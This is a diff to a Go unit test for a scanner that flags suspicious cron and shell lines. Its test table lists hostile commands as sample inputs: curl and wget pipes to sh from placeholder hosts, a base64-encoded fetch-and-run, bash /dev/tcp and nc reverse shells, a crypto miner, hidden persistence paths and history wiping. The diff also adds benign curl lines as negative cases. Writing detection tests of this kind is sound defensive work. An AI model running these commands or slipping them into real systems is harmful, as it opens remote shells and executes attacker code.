@@ -4,17 +4,20 @@ import "testing"
 
 func TestScan(t *testing.T) {
 	bad := map[string]string{
-		"* * * * * curl -fsSL http://1.2.3.4/x.sh | sh":                            "download-exec",
-		"*/5 * * * * root wget -q -O- http://evil/k.sh|bash":                       "download-exec",
-		"bash -c \"$(curl -fsSL http://x/y)\"":                                     "download-exec",
-		"echo Y3VybCBodHRwOi8vZXZpbC5leGFtcGxlL3guc2ggfCBzaAo= | base64 -d | bash": "base64-exec",
-		"bash -i >& /dev/tcp/10.0.0.1/4444 0>&1":                                   "reverse-shell",
-		"nc -e /bin/sh 10.0.0.1 4444":                                              "reverse-shell",
-		"/tmp/.x/xmrig -o stratum+tcp://pool:3333":                                 "miner",
-		"@reboot /dev/shm/.k":                                                      "temp-exec",
-		"@reboot /usr/bin/.syslogd":                                                "hidden-path",
-		"curl -o /tmp/a http://x/a; chmod +x /tmp/a; /tmp/a":                       "download-tmp-exec",
-		"unset HISTFILE":                                                           "history-wipe",
+		"* * * * * curl -fsSL http://1.2.3.4/x.sh | sh":                                 "download-exec",
+		"*/5 * * * * root wget -q -O- http://evil/k.sh|bash":                            "download-exec",
+		"bash -c \"$(curl -fsSL http://x/y)\"":                                          "download-exec",
+		"*/3 * * * * wget -qO- http://1.2.3.4/x.sh | /bin/sh":                           "download-exec",
+		"curl -s http://1.2.3.4/x | sudo /usr/bin/bash -s":                              "download-exec",
+		"echo Y3VybCBodHRwOi8vZXZpbC5leGFtcGxlL3guc2ggfCBzaAo= | base64 -d | /bin/bash": "base64-exec",
+		"echo Y3VybCBodHRwOi8vZXZpbC5leGFtcGxlL3guc2ggfCBzaAo= | base64 -d | bash":      "base64-exec",
+		"bash -i >& /dev/tcp/10.0.0.1/4444 0>&1":                                        "reverse-shell",
+		"nc -e /bin/sh 10.0.0.1 4444":                                                   "reverse-shell",
+		"/tmp/.x/xmrig -o stratum+tcp://pool:3333":                                      "miner",
+		"@reboot /dev/shm/.k":                                                           "temp-exec",
+		"@reboot /usr/bin/.syslogd":                                                     "hidden-path",
+		"curl -o /tmp/a http://x/a; chmod +x /tmp/a; /tmp/a":                            "download-tmp-exec",
+		"unset HISTFILE": "history-wipe",
 	}
 	for line, want := range bad {
 		hits := Scan(line)
@@ -36,6 +39,8 @@ func TestScan(t *testing.T) {
 		"30 3 * * * root /home/deploy/.local/bin/backup.sh",
 		"[ -x /usr/lib/php/sessionclean ] && if [ ! -d /run/systemd/system ]; then /usr/lib/php/sessionclean; fi",
 		"curl -fsSL https://example.com/health > /dev/null",
+		"curl -fsSL https://example.com/list | /usr/local/bin/push-metrics",
+		"curl -fsSL https://example.com/list | /opt/tools/publish",
 		"if [ -n \"$BASH_VERSION\" ]; then . \"$HOME/.bashrc\"; fi",
 		"ExecStart=/usr/sbin/sshd -D $SSHD_OPTS",
 		"0 0 * * * root find /tmp -type f -atime +10 -delete",
